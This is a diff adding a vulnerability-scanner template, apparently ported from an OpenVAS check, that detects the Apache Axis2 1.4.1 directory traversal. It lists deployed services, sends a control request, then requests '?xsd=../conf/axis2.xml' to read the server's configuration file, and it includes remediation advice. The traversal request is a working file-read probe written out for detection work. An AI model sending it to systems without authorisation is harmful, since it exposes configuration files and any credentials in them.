@@ -1,0 +1,167 @@
+# Apache Axis2 1.4.1 — directory traversal in the "xsd" parameter discloses axis2.xml
+#
+# The "xsd" parameter of a web service URL of Apache Axis2 (up to 1.4.1) is not checked for "../", so
+# <service URL>?xsd=../conf/axis2.xml returns the Axis2 configuration file.
+#
+# Detection (QoD 75), on the Axis2 web application (/axis2 or the web root):
+#   1. GET <dir>/services/listServices lists the deployed services (the default "Version" service is tried too).
+#   2. Control: <service URL>?xsd=../conf/<random>.xml must NOT return the configuration marker.
+#   3. <service URL>?xsd=../conf/axis2.xml must return <axisconfig name="AxisJava2.0">.
+# The request only reads a configuration file. The control rules out services that answer every xsd request alike.
+#
+# Ported from OpenVAS/Greenbone NVT 2015/apache/sw_axis2_40343.nasl (GPL-2.0-only).
+# Improvement over the NVT: it needs no separate product detection (the services are read from listServices), and
+# the random-path control.
+uid: 309a67ea-9a65-40a1-a455-6211b71002be
+name: "Apache Axis2 xsd parameter configuration disclosure"
+description: |
+  Detects the directory traversal in the xsd parameter of Apache Axis2 (up to 1.4.1) that returns the Axis2
+  configuration file.
+
+  The test reads the service list from /services/listServices (the default Version service is tried as well) in the
+  /axis2 directory and in the web root, then requests <service URL>?xsd=../conf/axis2.xml and reports the finding
+  when the reply holds the axisconfig root element. A control request for a path that does not exist must not hold
+  it, which rules out services that answer every xsd request alike. The request only reads a configuration file.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [apache, axis2, directory-traversal, file-read]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ rnd: "noctis" + rand_hex(8) }
+    store_as: g
+
+  - id: init-found
+    action: set_var
+    var_name: found
+    var_value: ""
+
+  - id: init-list
+    action: set_var
+    var_name: lst
+    var_value: {status: 0, body: ""}
+    loop:
+      over: ["/axis2", ""]
+      var: adir
+
+  - id: init-svc
+    action: set_var
+    var_name: sv
+    var_value: {a: "Version", b: "", c: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: init-p0
+    action: set_var
+    var_name: p0
+    var_value: {status: 0, body: ""}
+
+  - id: init-p1
+    action: set_var
+    var_name: p1
+    var_value: {status: 0, body: ""}
+
+  - id: init-p2
+    action: set_var
+    var_name: p2
+    var_value: {status: 0, body: ""}
+
+  - id: list
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{adir}}/services/listServices"
+    condition: 'found == ""'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: lst
+
+  - id: services
+    action: script
+    store_as: sv
+    code: |
+      let out = ["Version"];
+      let b = if type_of(lst.body) == "string" { lst.body } else { "" };
+      for frag in split(b, "/services/") {
+        let m = eregmatch("^([A-Za-z0-9_.$-]+)\\?wsdl", frag);
+        if type_of(m) == "array" && m.len() >= 2 && !(m[1] in out) && out.len() < 3 { out.push(m[1]); }
+      }
+      #{ a: out[0], b: if out.len() > 1 { out[1] } else { "" }, c: if out.len() > 2 { out[2] } else { "" } }
+
+  - id: control
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{adir}}/services/{{sv.a}}?xsd=../conf/{{g.rnd}}.xml"
+    condition: 'found == "" && lst.status == 200'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: ctl
+
+  - id: probe0
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{adir}}/services/{{sv.a}}?xsd=../conf/axis2.xml"
+    condition: 'found == "" && ctl.status > 0'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: p0
+
+  - id: probe1
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{adir}}/services/{{sv.b}}?xsd=../conf/axis2.xml"
+    condition: 'found == "" && ctl.status > 0 && sv.b != ""'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: p1
+
+  - id: probe2
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{adir}}/services/{{sv.c}}?xsd=../conf/axis2.xml"
+    condition: 'found == "" && ctl.status > 0 && sv.c != ""'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: p2
+
+  - id: verdict
+    action: script
+    store_as: found
+    code: |
+      let has = |r| { r.status == 200 && type_of(r.body) == "string" && stridx(r.body, "<axisconfig name=\"AxisJava2.0\">") >= 0 };
+      if found != "" { found }
+      else if ctl.status > 0 && !has.call(ctl) && (has.call(p0) || has.call(p1) || has.call(p2)) { adir + "/services/" }
+      else { "" }
+
+  - id: report
+    action: match
+    source: found
+    pattern: "/services/$"
+    on_match:
+      finding:
+        title: "Apache Axis2 xsd parameter configuration disclosure"
+        description: "A web service of Apache Axis2 returned its axis2.xml configuration file for a request with the xsd parameter set to ../conf/axis2.xml, while a request for a path that does not exist returned nothing of the kind: the xsd parameter is open to directory traversal."
+        remediation: "Upgrade Apache Axis2 to a release later than 1.4.1 and do not expose the Axis2 web application to untrusted networks."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{found}}<service>?xsd=../conf/axis2.xml on port {{port}} returned the axisconfig root element; a request for a missing path did not"
+      stop: true
